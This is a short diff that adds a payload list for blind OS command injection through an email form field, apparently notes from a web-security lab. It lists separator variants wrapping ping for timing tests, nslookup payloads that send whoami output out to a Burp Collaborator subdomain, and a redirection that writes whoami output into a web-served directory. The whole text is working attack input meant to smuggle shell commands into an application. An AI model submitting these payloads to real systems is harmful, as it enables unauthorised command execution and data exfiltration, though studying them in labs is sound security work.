@@ -1,0 +1,17 @@
+Payloads to try
+
+Since you don't know the OS or how the command is structured, try these injection variants — submit each in the email field:
+
+||ping -c 10 127.0.0.1||
+; ping -c 10 127.0.0.1 ;
+| ping -c 10 127.0.0.1 |
+& ping -c 10 127.0.0.1 &
+` ping -c 10 127.0.0.1 `
+$(ping -c 10 127.0.0.1)
+
+Blind OS command injection with out-of-band interaction
+email=x||nslookup+x.BURP-COLLABORATOR-SUBDOMAIN||
+||nslookup+`whoami`.BURP-COLLABORATOR-SUBDOMAIN||
+
+Blind OS command injection with output redirection"
+email=||whoami>/var/www/images/output.txt||
